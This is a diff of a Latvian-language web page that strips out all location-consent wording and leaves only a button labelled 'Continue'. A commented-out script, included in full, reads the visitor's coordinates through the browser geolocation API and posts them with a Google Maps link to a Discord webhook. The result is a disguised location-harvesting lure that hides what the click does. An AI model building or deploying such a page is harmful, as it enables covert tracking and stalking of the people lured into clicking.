@@ -1,169 +1,106 @@
 <!DOCTYPE html>
 <html lang="lv">
 <head>
-  <meta charset="utf-8" />
-  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
   <title>Turpināt</title>
 
   <style>
-    :root{
-      --bg1:#0b0b10;
-      --bg2:#121223;
-      --card: rgba(255,255,255,.06);
-      --border: rgba(255,255,255,.12);
-      --text: rgba(255,255,255,.92);
-      --muted: rgba(255,255,255,.70);
-      --btn1:#ffffff;
-      --btnText:#0b0b10;
-      --shadow: 0 20px 60px rgba(0,0,0,.55);
-    }
-    *{ box-sizing:border-box; }
     body{
       margin:0;
-      min-height:100vh;
+      height:100vh;
+      background:#0b0b10;
+      display:flex;
+      align-items:center;
+      justify-content:center;
       font-family: system-ui, -apple-system, Segoe UI, Roboto, Arial, sans-serif;
-      color:var(--text);
-      background:
-        radial-gradient(1200px 700px at 70% 20%, rgba(120,80,255,.18), transparent 60%),
-        radial-gradient(900px 600px at 20% 80%, rgba(0,220,255,.12), transparent 60%),
-        linear-gradient(180deg, var(--bg1), var(--bg2));
-      display:flex;
-      align-items:center;
-      justify-content:center;
-      padding:18px;
     }
-    .phone{
-      width:min(420px, 100%);
-      border:1px solid var(--border);
-      background: linear-gradient(180deg, rgba(255,255,255,.07), rgba(255,255,255,.04));
-      box-shadow: var(--shadow);
-      border-radius:26px;
-      overflow:hidden;
-      position:relative;
-    }
-    .topbar{
-      height:48px;
-      display:flex;
-      align-items:center;
-      justify-content:center;
-      border-bottom:1px solid rgba(255,255,255,.08);
-      backdrop-filter: blur(10px);
-      font-weight:600;
-      letter-spacing:.2px;
-    }
-    .content{
-      padding:22px 18px 18px;
-      text-align:center;
-    }
-    .title{
-      font-size:20px;
-      margin:14px 0 6px;
-      font-weight:700;
-    }
-    .subtitle{
-      margin:0 auto 16px;
-      max-width:320px;
-      color:var(--muted);
-      font-size:14px;
-      line-height:1.35;
-    }
-    .card{
-      margin:14px auto 18px;
-      width:100%;
-      max-width:360px;
-      background: var(--card);
-      border:1px solid rgba(255,255,255,.10);
-      border-radius:18px;
-      padding:14px;
-      text-align:left;
-    }
-    .row{
-      display:flex;
-      gap:10px;
-      align-items:flex-start;
-      padding:10px 8px;
-      border-radius:14px;
-    }
-    .dot{
-      width:10px;height:10px;border-radius:50%;
-      background: rgba(255,255,255,.85);
-      margin-top:4px;
-      flex:0 0 auto;
-    }
-    .row b{ display:block; font-size:13px; margin-bottom:2px; }
-    .row span{ display:block; color:var(--muted); font-size:12px; line-height:1.25; }
 
     button{
-      width:100%;
+      width:90%;
       max-width:360px;
-      border:0;
-      padding:14px 16px;
-      border-radius:16px;
-      font-size:16px;
+      padding:16px;
+      font-size:18px;
       font-weight:700;
+      border-radius:14px;
+      border:none;
+      background:#ffffff;
+      color:#000;
       cursor:pointer;
-      background: var(--btn1);
-      color: var(--btnText);
-      transition: transform .06s ease, opacity .2s ease;
-    }
-    button:active{ transform: scale(.99); opacity:.92; }
-
-    #status{
-      margin:12px 0 6px;
-      color: var(--muted);
-      font-size:13px;
-      min-height:18px;
     }
 
-    .footer{
-      padding:14px 18px 18px;
-      border-top:1px solid rgba(255,255,255,.08);
-      color: rgba(255,255,255,.55);
-      font-size:12px;
-      text-align:center;
+    button:active{
+      transform:scale(0.98);
     }
   </style>
 </head>
 
 <body>
-  <div class="phone">
-    <div class="topbar">Turpināt</div>
 
-    <div class="content">
-      <div class="title">Atļaut piekļuvi atrašanās vietai</div>
-      <p class="subtitle">
-        Lai turpinātu, lūdzu apstiprini atrašanās vietas kopīgošanu. Tu vari atcelt jebkurā brīdī pārlūka iestatījumos.
-      </p>
+  <!-- TIKAI poga -->
+  <button onclick="sendLocation()">Turpināt</button>
 
-      <div class="card">
-        <div class="row">
-          <div class="dot"></div>
-          <div>
-            <b>Kas tiks izmantots</b>
-            <span>Platums/garums un aptuvenā precizitāte.</span>
-          </div>
-        </div>
-        <div class="row">
-          <div class="dot"></div>
-          <div>
-            <b>Kad tas notiek</b>
-            <span>Tikai pēc tam, kad nospied “Turpināt” un apstiprini “Allow”.</span>
-          </div>
-        </div>
-      </div>
+  <!--<!DOCTYPE html>
+<html>
+<head>
+  <title>Share Location</title>
+</head>
+<body style="text-align:center; font-family:Arial; margin-top:50px;">
 
-      <!-- Šī poga izsauc TAVU esošo sendLocation() -->
-      <button onclick="sendLocation()">Turpināt</button>
+  <h2>Allow location access</h2>
+  <button onclick="sendLocation()">Allow Location</button>
+  <p id="status">Waiting...</p>
 
-      <div id="status">Waiting...</div>
-    </div>
+  <script>
+    // ✅ PUT YOUR REAL DISCORD WEBHOOK URL BETWEEN THE QUOTES
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/ID/TOKEN";
 
-    <div class="footer">
-      Piezīme: atrašanās vieta tiek kopīgota tikai ar tavu piekrišanu.
-    </div>
-  </div>
+    function sendLocation() {
+      const status = document.getElementById("status");
+      status.innerText = "Button clicked ✅";
 
-  <!-- ŠEIT atstāj savu esošo <script> (nemaini) -->
-  <!-- <script> ... tavs sendLocation kods ... </script> -->
+      if (!navigator.geolocation) {
+        status.innerText = "Geolocation not supported ❌";
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(
+        function (pos) {
+          const lat = pos.coords.latitude;
+          const lon = pos.coords.longitude;
+          const maps = "https://maps.google.com/?q=" + lat + "," + lon;
+
+          status.innerText = "Location received ✅";
+
+          fetch(WEBHOOK_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              content:
+                "📍 Location received\n" +
+                maps + "\n" +
+                "Lat: " + lat + "\n" +
+                "Lon: " + lon
+            })
+          });
+
+          status.innerText = "Location sent to Discord ✅";
+        },
+        function (err) {
+          status.innerText = "Location denied ❌";
+        }
+      );
+    }
+  </script>
+
 </body>
-</html>
+</html>  -->
+  <!--
+  <script>
+    function sendLocation() {
+      ...
+    }
+  </script>
+  -->
+
+</body>
